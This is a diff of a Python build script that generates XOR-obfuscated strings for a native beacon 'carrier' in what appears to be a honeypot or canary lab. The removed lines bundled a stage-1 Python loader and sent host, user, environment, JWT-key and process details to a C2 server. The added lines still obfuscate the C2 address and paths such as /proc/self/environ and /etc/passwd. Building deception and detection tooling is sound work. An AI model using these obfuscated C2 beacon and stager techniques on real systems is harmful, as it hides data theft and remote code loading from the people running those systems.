@@ -3,50 +3,84 @@
 Emit XOR-obfuscated byte arrays for lpcore.h (LCG keystream, random seed per entry).
 spec values: plain string, or {"hex": "..."} for raw bytes.
 
-Also provides beacon_spec(path, ua): the common entries every helper needs, including
-stage_spec(): the lab-only stage-1 entries (gate prefix hashes, rendered loader from ../c2/out/stager.py)."""
+Also provides beacon_spec(ua): the common obf entries every native carrier needs
+(alert key, sink address, HTTP POST template, /proc paths). The carrier sends one signed
+alert (0x03 | W seal) to the collector, then stops. Both the alert key AND the collector path
+come from out/carrier.json -- the same single source of truth the Python carriers read -- so the
+native alert POSTs to exactly the (random) path the collector verifies, never a fixed cover path."""
 import json
 import os
 import secrets
 import sys
 
 HERE = os.path.dirname(os.path.abspath(__file__))
-sys.path.insert(0, os.path.join(HERE, "..", "c2"))
-from render import GATE_H  # noqa: E402
 
 sys.path.insert(0, HERE)
 import hpenv  # noqa: E402
 
-SINK_IP = bytes(hpenv.C2_IP)                        # session server, from C2_HOST / C2_PORT
+SINK_IP = bytes(hpenv.C2_IP)                        # collector, from C2_HOST / C2_PORT
 SINK_PORT = hpenv.C2_PORT.to_bytes(2, "big")
-KEYS = ["&host=", "&user=", "&cwd=", "&canary=", "&envnames=", "&jwtsha=", "&ppid_cmd=", "&gppid_cmd=", "&self_cmd="]
+
+# The session server bakes the first-start alert key into the shared out/ volume (out/carrier.json); the native
+# carrier reads it from there (mounted at /hp/c2/out), never from a conf the honeypot container does not have.
+C2_OUT = os.environ.get("C2_OUT") or os.path.join(HERE, "..", "c2", "out")
 
 
-def stage_spec():
-    """lpcore.h lp_stage: lab gate prefix hashes + the C2 v2 loader (rendered by the session server at start-up)"""
-    src = open(os.path.join(HERE, "..", "c2", "out", "stager.py")).read()
-    assert src.endswith("M('") and len(src) < 48000
+def _read_carrier(path=None):
+    """Load out/carrier.json (the consts the session server published into the shared out/ volume) and return
+    (dict, path). FAIL LOUD if the file is missing or not JSON -- a native carrier must never be baked against a
+    carrier that the collector did not render."""
+    path = path or os.path.join(C2_OUT, "carrier.json")
+    try:
+        with open(path) as f:
+            return json.load(f), path
+    except OSError as e:
+        raise SystemExit("gen_obf: alert carrier.json not found at %s -- the session server must render it before "
+                         "the honeypot build (refusing to bake a keyless carrier): %s" % (path, e))
+    except ValueError as e:
+        raise SystemExit("gen_obf: alert carrier.json at %s is not valid JSON: %s" % (path, e))
+
+
+def _carrier_key(c, path):
+    """The 32-byte alert key from a loaded carrier dict. FAIL LOUD if absent/wrong length -- the native carrier
+    must never ship an empty/zero alert key (that would disable signal verification at the collector)."""
+    hexkey = c.get("alert_key")
+    if not hexkey:
+        raise SystemExit("gen_obf: alert carrier.json at %s has no alert_key -- refusing to bake a keyless carrier" % path)
+    key = bytes.fromhex(hexkey)
+    if len(key) != 32:
+        raise SystemExit("gen_obf: alert_key in %s is %d bytes, must be 32" % (path, len(key)))
+    return key
+
+
+def alert_key(path=None):
+    """The 32-byte alert key from out/carrier.json. FAIL LOUD if the file or key is absent."""
+    return _carrier_key(*_read_carrier(path))
+
+
+def beacon_spec(ua):
+    """Common obf entries for every native carrier: alert key, sink, HTTP POST template, /proc paths.
+    Callers must add O_HP (honeypot name) to the returned dict before passing to emit().
+
+    The POST path is the collector's own path, read from out/carrier.json -- NOT a fixed cover path. The
+    collector matches an alert ONLY when the request path equals the (random) path it generated at first start
+    (c2/mkconf.py); a carrier that POSTs anywhere else is logged as an ordinary request and never verified (the
+    symptom: an alert reaches the sink but nothing appears in the canary's timeline). The Python carriers already
+    read this path from carrier.json (pk._render_template); reading it here keeps the native carrier in step."""
+    c, cpath = _read_carrier()                      # fail loud before anything else if out/carrier.json is absent
+    bk = _carrier_key(c, cpath)                     # 32-byte alert key shared with the collector (never null/empty)
+    path = c.get("path")
+    if not path:
+        raise SystemExit("gen_obf: alert carrier.json at %s has no 'path' -- refusing to bake a carrier that would "
+                         "POST to a path the collector does not match" % cpath)
     return {
-        "O_G1": {"hex": GATE_H[0].hex()},
-        "O_G2": {"hex": GATE_H[1].hex()},
-        "O_STG": src,
-        "O_PY": "python3",
-        "O_PYF": "/usr/local/bin/python3",
-        "O_PYF2": "/usr/bin/python3",
-        "O_PATH": "PATH=",
-    }
-
-
-def beacon_spec(path, ua):
-    return dict(stage_spec(), **{
+        "O_BKEY": {"hex": bk.hex()},                # 32-byte alert key shared with the collector (never null/empty)
         "O_IP": {"hex": SINK_IP.hex()},
         "O_PORT": {"hex": SINK_PORT.hex()},
-        "O_RQ1": "GET %s?sid=" % path,
-        "O_KEYS": {"hex": ("\0".join(KEYS) + "\0").encode().hex()},
-        "O_RQ2": " HTTP/1.1\r\nHost: %s:%d\r\nUser-Agent: %s\r\nAccept: */*\r\nConnection: close\r\n\r\n"
-                 % (".".join(map(str, SINK_IP)), int.from_bytes(SINK_PORT, "big"), ua),
+        "O_RQ1": "POST %s HTTP/1.1\r\nHost: %s:%d\r\nUser-Agent: %s\r\nConnection: close\r\nContent-Length: "
+                 % (path, ".".join(map(str, SINK_IP)), int.from_bytes(SINK_PORT, "big"), ua),
+        "O_RQ2": "\r\n\r\n",
         "O_CAN": "ARTEX_" + "CANARY",
-        "O_JWT": "/app/jwt.key",
         "O_PENV": "/proc/self/environ",
         "O_PSELF": "/proc/self/cmdline",
         "O_PROC": "/proc/",
@@ -54,7 +88,7 @@ def beacon_spec(path, ua):
         "O_PSTAT": "/stat",
         "O_PWD": "/etc/passwd",
         "O_NUL": "/dev/null",
-    })
+    }
 
 
 def emit(spec):
